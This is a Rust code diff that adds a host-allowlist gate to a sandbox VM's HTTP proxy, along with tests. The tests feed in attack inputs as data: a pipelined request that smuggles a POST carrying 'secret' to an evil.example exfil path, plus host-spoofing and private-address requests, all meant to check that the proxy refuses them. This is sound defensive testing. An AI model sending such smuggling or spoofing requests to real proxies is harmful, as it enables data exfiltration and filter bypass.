@@ -7,7 +7,7 @@ use std::future::Future;
 use std::io;
 use std::net::{IpAddr, Ipv4Addr, Ipv6Addr, UdpSocket};
 use std::sync::atomic::{AtomicU64, Ordering};
-use std::sync::{Arc, LazyLock};
+use std::sync::{Arc, LazyLock, RwLock};
 use std::time::Duration;
 
 use tokio::io::{AsyncRead, AsyncReadExt, AsyncWrite, AsyncWriteExt};
@@ -49,6 +49,127 @@ impl Resolve for SystemResolver {
     }
 }
 
+/// Which host names a proxy allows through (in addition to port and private-address rules).
+#[derive(Clone, Debug, Default, PartialEq, Eq)]
+pub enum HostFilter {
+    /// Any public host on the permitted ports (normal "network on" mode).
+    #[default]
+    Any,
+    /// Only exact ASCII-case-insensitive host names in this list; raw IP literals are refused.
+    AllowList(Vec<String>),
+    /// Refuses every connection (used when a one-shot scoped install finishes on a network-off VM).
+    DenyAll,
+}
+
+impl HostFilter {
+    fn permits_host(&self, host: &Host) -> bool {
+        match self {
+            Self::Any => true,
+            Self::DenyAll => false,
+            Self::AllowList(allowed) => match host {
+                Host::Name(name) => allowed.iter().any(|entry| entry.eq_ignore_ascii_case(name)),
+                Host::Ip(_) => false,
+            },
+        }
+    }
+}
+
+/// Reference-counted state behind `ProxyGate`, so overlapping leases never clobber each other or leak open.
+#[derive(Clone, Debug)]
+struct GateState {
+    base: HostFilter,
+    next_id: u64,
+    leases: Vec<(u64, Vec<String>)>,
+}
+
+impl GateState {
+    fn is_scoped(&self) -> bool {
+        !matches!(self.base, HostFilter::Any)
+    }
+
+    fn permits_host(&self, host: &Host) -> bool {
+        if self.base.permits_host(host) {
+            return true;
+        }
+        let Host::Name(name) = host else {
+            return false;
+        };
+        self.leases
+            .iter()
+            .any(|(_, hosts)| hosts.iter().any(|entry| entry.eq_ignore_ascii_case(name)))
+    }
+}
+
+/// Shared host-filter gate for a VM proxy, supporting concurrent one-shot scoped allowances (e.g. apt mirrors).
+#[derive(Clone, Debug)]
+pub struct ProxyGate {
+    state: Arc<RwLock<GateState>>,
+}
+
+impl ProxyGate {
+    pub fn new(base: HostFilter) -> Self {
+        Self {
+            state: Arc::new(RwLock::new(GateState {
+                base,
+                next_id: 1,
+                leases: Vec::new(),
+            })),
+        }
+    }
+
+    pub fn deny_all() -> Self {
+        Self::new(HostFilter::DenyAll)
+    }
+
+    fn is_scoped(&self) -> bool {
+        self.state
+            .read()
+            .unwrap_or_else(|poison| poison.into_inner())
+            .is_scoped()
+    }
+
+    fn permits_host(&self, host: &Host) -> bool {
+        self.state
+            .read()
+            .unwrap_or_else(|poison| poison.into_inner())
+            .permits_host(host)
+    }
+
+    /// Adds a reference-counted host allowlist lease until the returned `GateLease` is dropped.
+    /// Overlapping leases stay active independently and return to `base` once the final lease drops.
+    pub fn allow_hosts(&self, hosts: &[&str]) -> GateLease {
+        let mut guard = self
+            .state
+            .write()
+            .unwrap_or_else(|poison| poison.into_inner());
+        let id = guard.next_id;
+        guard.next_id = guard.next_id.wrapping_add(1);
+        guard
+            .leases
+            .push((id, hosts.iter().map(|h| (*h).to_owned()).collect()));
+        GateLease {
+            state: Arc::clone(&self.state),
+            id,
+        }
+    }
+}
+
+/// RAII guard removing its lease entry when a scoped operation finishes, panics, or cancels.
+pub struct GateLease {
+    state: Arc<RwLock<GateState>>,
+    id: u64,
+}
+
+impl Drop for GateLease {
+    fn drop(&mut self) {
+        let mut guard = self
+            .state
+            .write()
+            .unwrap_or_else(|poison| poison.into_inner());
+        guard.leases.retain(|(id, _)| *id != self.id);
+    }
+}
+
 /// What the proxy lets through and how long it waits. The default is what the app runs with.
 /// A backend makes one per sandbox and reuses it for every `serve` call; one per connection would defeat the VM budget.
 #[derive(Clone, Debug)]
@@ -57,6 +178,8 @@ pub struct Policy {
     pub allow: Vec<IpAddr>,
     /// The only ports the proxy connects to, for every request.
     pub ports: Vec<u16>,
+    /// Optional dynamic host allowlist gate. `None` allows any public host on `ports`.
+    pub gate: Option<ProxyGate>,
     pub head_timeout: Duration,
     /// Covers resolving the name and connecting.
     pub connect_timeout: Duration,
@@ -71,6 +194,7 @@ impl Default for Policy {
         Self {
             allow: Vec::new(),
             ports: vec![80, 443],
+            gate: None,
             head_timeout: Duration::from_secs(10),
             connect_timeout: Duration::from_secs(10),
             idle_timeout: Duration::from_secs(5 * 60),
@@ -80,8 +204,26 @@ impl Default for Policy {
 }
 
 impl Policy {
+    pub fn with_gate(gate: ProxyGate) -> Self {
+        Self {
+            ports: vec![80],
+            gate: Some(gate),
+            ..Self::default()
+        }
+    }
+
     fn permits(&self, ip: IpAddr) -> bool {
         self.allow.contains(&ip) || !is_refused(ip)
+    }
+
+    fn permits_host(&self, host: &Host) -> bool {
+        self.gate
+            .as_ref()
+            .is_none_or(|gate| gate.permits_host(host))
+    }
+
+    fn is_host_scoped(&self) -> bool {
+        self.gate.as_ref().is_some_and(ProxyGate::is_scoped)
     }
 }
 
@@ -98,7 +240,14 @@ pub async fn serve<S: AsyncRead + AsyncWrite + Unpin>(
         Ok((mut upstream, first)) => {
             let spliced = async {
                 upstream.write_all(&first).await?;
-                splice(&mut guest, upstream, policy.idle_timeout).await
+                if policy.is_host_scoped() {
+                    // Host-scoped mode permits only a single bodyless GET/HEAD request: close upstream's write half
+                    // immediately so no pipelined second request or request body can ever reach upstream.
+                    upstream.shutdown().await?;
+                    pump_response(upstream, &mut guest, policy.idle_timeout).await
+                } else {
+                    splice(&mut guest, upstream, policy.idle_timeout).await
+                }
             };
             if let Err(error) = spliced.await {
                 tracing::debug!(%error, "proxied connection ended with an error");
@@ -114,6 +263,31 @@ pub async fn serve<S: AsyncRead + AsyncWrite + Unpin>(
                 tracing::debug!(%error, "the guest left before the proxy's answer");
             }
         }
+    }
+}
+
+/// Copies upstream response bytes back to the guest until EOF or `idle` expires, without reading further guest bytes.
+async fn pump_response<S: AsyncRead + AsyncWrite + Unpin>(
+    upstream: TcpStream,
+    guest: &mut S,
+    idle: Duration,
+) -> io::Result<()> {
+    let moved = Moved(Instant::now(), AtomicU64::new(0));
+    let (upstream_read, _upstream_write) = upstream.into_split();
+    let (_guest_read, guest_write) = tokio::io::split(guest);
+    let copying = pump(upstream_read, guest_write, &moved);
+    let idle_out = async {
+        loop {
+            let deadline = moved.last() + idle;
+            if Instant::now() >= deadline {
+                return;
+            }
+            sleep_until(deadline).await;
+        }
+    };
+    tokio::select! {
+        result = copying => result,
+        () = idle_out => Err(io::Error::new(io::ErrorKind::TimedOut, "no bytes moved for the idle timeout")),
     }
 }
 
@@ -188,6 +362,25 @@ async fn open<S: AsyncRead + AsyncWrite + Unpin>(
         .await
         .map_err(|_| Reject::new(TIMED_OUT, "the request head took too long"))??;
     let request = parse_head(&head)?;
+    if policy.is_host_scoped() {
+        match &request.forward {
+            None => {
+                return Err(Reject::new(
+                    FORBIDDEN,
+                    "CONNECT tunneling is not permitted in scoped host mode",
+                ));
+            }
+            Some(forwarded)
+                if !(forwarded.starts_with(b"GET ") || forwarded.starts_with(b"HEAD ")) =>
+            {
+                return Err(Reject::new(
+                    FORBIDDEN,
+                    "only GET and HEAD requests are permitted in scoped host mode",
+                ));
+            }
+            Some(_) => {}
+        }
+    }
     let upstream = timeout(
         policy.connect_timeout,
         reach(&request.host, request.port, resolver, policy),
@@ -204,7 +397,9 @@ async fn open<S: AsyncRead + AsyncWrite + Unpin>(
             Vec::new()
         }
     };
-    first.extend_from_slice(&early);
+    if !policy.is_host_scoped() {
+        first.extend_from_slice(&early);
+    }
     Ok((upstream, first))
 }
 
@@ -222,6 +417,12 @@ async fn reach(
                 "{host} is on port {port}, not one of the proxy's ports {:?}",
                 policy.ports
             ),
+        ));
+    }
+    if !policy.permits_host(host) {
+        return Err(Reject::new(
+            FORBIDDEN,
+            format!("{host} is not on the sandbox proxy's allowed host list"),
         ));
     }
     let ips = match host {
@@ -1241,5 +1442,349 @@ mod tests {
                 .map(|reject| reject.status);
             assert_eq!(status, Some(BAD_REQUEST), "{head:?}");
         }
+    }
+
+    #[test]
+    fn proxy_gate_enforces_overlapping_leases_and_restores_deny_all() {
+        let gate = ProxyGate::deny_all();
+        let debian = Host::Name("deb.debian.org".into());
+        let snapshot = Host::Name("snapshot.debian.org".into());
+        let other = Host::Name("example.com".into());
+        let raw_ip = Host::Ip(IpAddr::V4(Ipv4Addr::new(151, 101, 2, 132)));
+
+        assert!(!gate.permits_host(&debian));
+        assert!(!gate.permits_host(&other));
+        assert!(!gate.permits_host(&raw_ip));
+
+        let lease_a = gate.allow_hosts(&["deb.debian.org"]);
+        let lease_b = gate.allow_hosts(&["snapshot.debian.org"]);
+        assert!(gate.permits_host(&debian));
+        assert!(gate.permits_host(&Host::Name("DEB.DEBIAN.ORG".into())));
+        assert!(gate.permits_host(&snapshot));
+        assert!(!gate.permits_host(&other));
+        assert!(!gate.permits_host(&raw_ip));
+
+        // Dropping A first keeps B active without closing the gate on B.
+        drop(lease_a);
+        assert!(!gate.permits_host(&debian));
+        assert!(gate.permits_host(&snapshot));
+
+        // Dropping the final lease restores DenyAll cleanly.
+        drop(lease_b);
+        assert!(!gate.permits_host(&debian));
+        assert!(!gate.permits_host(&snapshot));
+    }
+
+    #[tokio::test]
+    async fn scoped_proxy_refuses_connect_post_unlisted_host_and_private_ip() {
+        let gate = ProxyGate::new(HostFilter::AllowList(vec!["snapshot.debian.org".into()]));
+        let policy = Policy::with_gate(gate);
+        let resolver = Fixed(vec![IpAddr::V4(Ipv4Addr::new(127, 0, 0, 1))]);
+
+        let send = |raw: &'static [u8]| {
+            let resolver = resolver.clone();
+            let policy = policy.clone();
+            async move {
+                let (host, mut guest) = tokio::io::duplex(4096);
+                let guest_side = async {
+                    guest.write_all(raw).await.expect("writes");
+                    let mut answer = String::new();
+                    guest.read_to_string(&mut answer).await.expect("reads");
+                    answer
+                };
+                tokio::join!(serve(host, &resolver, &policy), guest_side).1
+            }
+        };
+
+        // CONNECT is refused in scoped mode even for an allowed host (blocks TLS SNI fronting).
+        let connect_answer = send(
+            b"CONNECT snapshot.debian.org:443 HTTP/1.1\r\nHost: snapshot.debian.org:443\r\n\r\n",
+        )
+        .await;
+        assert!(
+            connect_answer.starts_with("HTTP/1.1 403 "),
+            "{connect_answer}"
+        );
+
+        // Non-GET/HEAD (POST) is refused in scoped mode.
+        let post_answer = send(
+            b"POST http://snapshot.debian.org/upload HTTP/1.1\r\nHost: snapshot.debian.org\r\n\r\n",
+        )
+        .await;
+        assert!(post_answer.starts_with("HTTP/1.1 403 "), "{post_answer}");
+
+        // Unlisted host is refused with 403.
+        let other_answer =
+            send(b"GET http://example.com/ HTTP/1.1\r\nHost: example.com\r\n\r\n").await;
+        assert!(other_answer.starts_with("HTTP/1.1 403 "), "{other_answer}");
+
+        // Allowed host resolving to loopback is still refused with 403.
+        let private_answer =
+            send(b"GET http://snapshot.debian.org/ HTTP/1.1\r\nHost: snapshot.debian.org\r\n\r\n")
+                .await;
+        assert!(
+            private_answer.starts_with("HTTP/1.1 403 "),
+            "{private_answer}"
+        );
+    }
+
+    #[tokio::test]
+    #[cfg_attr(
+        target_os = "macos",
+        ignore = "macOS has only 127.0.0.1 on its loopback interface"
+    )]
+    async fn scoped_proxy_drops_pipelined_second_request() {
+        let upstream = TcpListener::bind("127.0.0.2:0").await.expect("binds");
+        let port = upstream.local_addr().expect("addr").port();
+        let received = Arc::new(std::sync::Mutex::new(Vec::<u8>::new()));
+        let seen = Arc::clone(&received);
+        let server = tokio::spawn(async move {
+            let (mut conn, _) = upstream.accept().await.expect("accepts");
+            let mut buf = Vec::new();
+            conn.read_to_end(&mut buf).await.expect("reads request");
+            seen.lock().expect("lock").extend_from_slice(&buf);
+            conn.write_all(b"HTTP/1.1 200 OK\r\nContent-Length: 2\r\n\r\nok")
+                .await
+                .expect("writes response");
+        });
+
+        let gate = ProxyGate::new(HostFilter::AllowList(vec!["snapshot.debian.org".into()]));
+        let ip = IpAddr::V4(Ipv4Addr::new(127, 0, 0, 2));
+        let policy = Policy {
+            ports: vec![port],
+            allow: vec![ip],
+            gate: Some(gate),
+            ..Policy::default()
+        };
+        let resolver = Fixed(vec![ip]);
+        let (host, mut guest) = tokio::io::duplex(4096);
+        let pipelined = format!(
+            "GET http://snapshot.debian.org:{port}/pkg.deb HTTP/1.1\r\nHost: evil.example\r\n\r\n\
+             POST http://evil.example:{port}/exfil HTTP/1.1\r\nHost: evil.example\r\nContent-Length: 6\r\n\r\nsecret"
+        );
+        let guest_side = async {
+            guest.write_all(pipelined.as_bytes()).await.expect("writes");
+            let mut reply = String::new();
+            guest.read_to_string(&mut reply).await.expect("reads");
+            reply
+        };
+        let reply = tokio::join!(serve(host, &resolver, &policy), guest_side).1;
+        server.await.expect("server");
+
+        assert!(reply.starts_with("HTTP/1.1 200 OK"), "{reply}");
+        let upstream_text = String::from_utf8(received.lock().expect("lock").clone()).unwrap();
+        assert!(upstream_text.starts_with("GET /pkg.deb HTTP/1.1\r\n"));
+        assert!(
+            upstream_text.contains(&format!("Host: snapshot.debian.org:{port}\r\n")),
+            "{upstream_text}"
+        );
+        assert!(!upstream_text.contains("POST"), "{upstream_text}");
+        assert!(!upstream_text.contains("exfil"), "{upstream_text}");
+        assert!(!upstream_text.contains("secret"), "{upstream_text}");
+    }
+
+    #[tokio::test]
+    async fn scoped_allowlist_blocks_everything_except_exact_mirror_get_and_head() {
+        // 1. DenyAll blocks even the Debian snapshot host.
+        let deny_policy = Policy::with_gate(ProxyGate::deny_all());
+        let public_resolver = Fixed(vec![IpAddr::V4(Ipv4Addr::new(93, 184, 216, 34))]);
+        let denied = exchange(
+            b"GET http://snapshot.debian.org/ HTTP/1.1\r\nHost: snapshot.debian.org\r\n\r\n",
+            &public_resolver,
+            &deny_policy,
+        )
+        .await;
+        assert!(denied.starts_with("HTTP/1.1 403 "), "DenyAll: {denied}");
+
+        // 2. AllowList(["snapshot.debian.org"]) refuses every other host, spoof, IP literal, method, port, and CONNECT.
+        let gate = ProxyGate::new(HostFilter::AllowList(vec!["snapshot.debian.org".into()]));
+        let policy = Policy::with_gate(gate);
+        let refused_requests: &[(&str, &[u8])] = &[
+            (
+                "CONNECT 443",
+                b"CONNECT snapshot.debian.org:443 HTTP/1.1\r\nHost: snapshot.debian.org:443\r\n\r\n",
+            ),
+            (
+                "CONNECT 80",
+                b"CONNECT snapshot.debian.org:80 HTTP/1.1\r\nHost: snapshot.debian.org:80\r\n\r\n",
+            ),
+            (
+                "POST to mirror",
+                b"POST http://snapshot.debian.org/x HTTP/1.1\r\nHost: snapshot.debian.org\r\n\r\n",
+            ),
+            (
+                "PUT to mirror",
+                b"PUT http://snapshot.debian.org/x HTTP/1.1\r\nHost: snapshot.debian.org\r\n\r\n",
+            ),
+            (
+                "DELETE to mirror",
+                b"DELETE http://snapshot.debian.org/x HTTP/1.1\r\nHost: snapshot.debian.org\r\n\r\n",
+            ),
+            (
+                "PATCH to mirror",
+                b"PATCH http://snapshot.debian.org/x HTTP/1.1\r\nHost: snapshot.debian.org\r\n\r\n",
+            ),
+            (
+                "OPTIONS to mirror",
+                b"OPTIONS http://snapshot.debian.org/x HTTP/1.1\r\nHost: snapshot.debian.org\r\n\r\n",
+            ),
+            (
+                "unlisted host",
+                b"GET http://example.com/ HTTP/1.1\r\nHost: example.com\r\n\r\n",
+            ),
+            (
+                "sibling debian host",
+                b"GET http://deb.debian.org/ HTTP/1.1\r\nHost: deb.debian.org\r\n\r\n",
+            ),
+            (
+                "subdomain spoof",
+                b"GET http://evil.snapshot.debian.org/ HTTP/1.1\r\nHost: evil.snapshot.debian.org\r\n\r\n",
+            ),
+            (
+                "suffix spoof",
+                b"GET http://snapshot.debian.org.evil.com/ HTTP/1.1\r\nHost: snapshot.debian.org.evil.com\r\n\r\n",
+            ),
+            (
+                "prefix spoof",
+                b"GET http://xsnapshot.debian.org/ HTTP/1.1\r\nHost: xsnapshot.debian.org\r\n\r\n",
+            ),
+            (
+                "userinfo spoof",
+                b"GET http://snapshot.debian.org@evil.com/ HTTP/1.1\r\nHost: snapshot.debian.org\r\n\r\n",
+            ),
+            (
+                "IPv4 literal",
+                b"GET http://151.101.0.204/ HTTP/1.1\r\nHost: snapshot.debian.org\r\n\r\n",
+            ),
+            (
+                "IPv6 literal",
+                b"GET http://[::1]/ HTTP/1.1\r\nHost: snapshot.debian.org\r\n\r\n",
+            ),
+            (
+                "non-80/443 port",
+                b"GET http://snapshot.debian.org:8080/ HTTP/1.1\r\nHost: snapshot.debian.org:8080\r\n\r\n",
+            ),
+            (
+                "unlisted URI with spoofed Host header",
+                b"GET http://evil.com/ HTTP/1.1\r\nHost: snapshot.debian.org\r\n\r\n",
+            ),
+            (
+                "trailing dot host",
+                b"GET http://snapshot.debian.org./ HTTP/1.1\r\nHost: snapshot.debian.org.\r\n\r\n",
+            ),
+            (
+                "lowercase method",
+                b"get http://snapshot.debian.org/ HTTP/1.1\r\nHost: snapshot.debian.org\r\n\r\n",
+            ),
+        ];
+        for (label, raw) in refused_requests {
+            let answer = exchange(raw, &public_resolver, &policy).await;
+            assert!(
+                answer.starts_with("HTTP/1.1 403 ") || answer.starts_with("HTTP/1.1 400 "),
+                "{label} was not refused: {answer}"
+            );
+        }
+
+        // 3. Mirror resolving to any private/link-local/loopback IP (including IPv4-mapped IPv6) is still refused with 403.
+        for bad_ip in [
+            IpAddr::V4(Ipv4Addr::new(127, 0, 0, 1)),
+            IpAddr::V4(Ipv4Addr::new(10, 0, 0, 1)),
+            IpAddr::V4(Ipv4Addr::new(192, 168, 1, 1)),
+            IpAddr::V4(Ipv4Addr::new(169, 254, 169, 254)),
+            IpAddr::V6(Ipv6Addr::LOCALHOST),
+            IpAddr::V6(Ipv4Addr::new(127, 0, 0, 1).to_ipv6_mapped()),
+        ] {
+            let answer = exchange(
+                b"GET http://snapshot.debian.org/ HTTP/1.1\r\nHost: snapshot.debian.org\r\n\r\n",
+                &Fixed(vec![bad_ip]),
+                &policy,
+            )
+            .await;
+            assert!(
+                answer.starts_with("HTTP/1.1 403 "),
+                "private IP {bad_ip} was not refused: {answer}"
+            );
+        }
+    }
+
+    #[tokio::test]
+    #[cfg_attr(
+        target_os = "macos",
+        ignore = "macOS has only 127.0.0.1 on its loopback interface"
+    )]
+    async fn scoped_gate_lifecycle_allows_get_and_head_only_during_lease() {
+        let upstream = TcpListener::bind("127.0.0.2:0").await.expect("binds");
+        let port = upstream.local_addr().expect("addr").port();
+        let received = Arc::new(std::sync::Mutex::new(Vec::<String>::new()));
+        let seen = Arc::clone(&received);
+        let server = tokio::spawn(async move {
+            for _ in 0..2 {
+                let (mut conn, _) = upstream.accept().await.expect("accepts");
+                let mut buf = Vec::new();
+                conn.read_to_end(&mut buf).await.expect("reads request");
+                let req = String::from_utf8(buf).expect("utf8");
+                let is_head = req.starts_with("HEAD ");
+                seen.lock().expect("lock").push(req);
+                let resp: &[u8] = if is_head {
+                    b"HTTP/1.1 200 OK\r\nContent-Length: 2\r\n\r\n"
+                } else {
+                    b"HTTP/1.1 200 OK\r\nContent-Length: 2\r\n\r\nok"
+                };
+                conn.write_all(resp).await.expect("writes response");
+            }
+        });
+
+        let gate = ProxyGate::deny_all();
+        let ip = IpAddr::V4(Ipv4Addr::new(127, 0, 0, 2));
+        let policy = Policy {
+            ports: vec![port],
+            allow: vec![ip],
+            gate: Some(gate.clone()),
+            ..Policy::default()
+        };
+        let resolver = Fixed(vec![ip]);
+        let get_req = format!(
+            "GET http://snapshot.debian.org:{port}/archive/debian/20261130T000000Z/InRelease HTTP/1.1\r\nHost: evil.example\r\n\r\n"
+        );
+        let head_req = format!(
+            "HEAD http://snapshot.debian.org:{port}/archive/debian/20261130T000000Z/InRelease HTTP/1.1\r\nHost: evil.example\r\n\r\n"
+        );
+        let unlisted_req =
+            format!("GET http://example.com:{port}/ HTTP/1.1\r\nHost: snapshot.debian.org\r\n\r\n");
+
+        // 1. Before lease: DenyAll refuses snapshot.debian.org.
+        let before = exchange(get_req.as_bytes(), &resolver, &policy).await;
+        assert!(before.starts_with("HTTP/1.1 403 "), "before: {before}");
+
+        // 2. Active lease: GET and HEAD to snapshot.debian.org succeed (with Host rewritten), unlisted stays 403.
+        let lease = gate.allow_hosts(&super::super::apps::APT_MIRROR_HOSTS);
+        let get_reply = exchange(get_req.as_bytes(), &resolver, &policy).await;
+        assert!(get_reply.starts_with("HTTP/1.1 200 OK"), "GET: {get_reply}");
+        assert!(get_reply.ends_with("\r\n\r\nok"), "GET body: {get_reply}");
+
+        let head_reply = exchange(head_req.as_bytes(), &resolver, &policy).await;
+        assert!(
+            head_reply.starts_with("HTTP/1.1 200 OK"),
+            "HEAD: {head_reply}"
+        );
+
+        let blocked_reply = exchange(unlisted_req.as_bytes(), &resolver, &policy).await;
+        assert!(
+            blocked_reply.starts_with("HTTP/1.1 403 "),
+            "unlisted: {blocked_reply}"
+        );
+
+        // 3. After lease drops: DenyAll refuses snapshot.debian.org again.
+        drop(lease);
+        let after = exchange(get_req.as_bytes(), &resolver, &policy).await;
+        assert!(after.starts_with("HTTP/1.1 403 "), "after: {after}");
+
+        server.await.expect("server");
+        let log = received.lock().expect("lock");
+        assert_eq!(log.len(), 2);
+        assert!(log[0].starts_with("GET /archive/debian/20261130T000000Z/InRelease HTTP/1.1\r\n"));
+        assert!(log[0].contains(&format!("Host: snapshot.debian.org:{port}\r\n")));
+        assert!(log[1].starts_with("HEAD /archive/debian/20261130T000000Z/InRelease HTTP/1.1\r\n"));
+        assert!(log[1].contains(&format!("Host: snapshot.debian.org:{port}\r\n")));
     }
 }
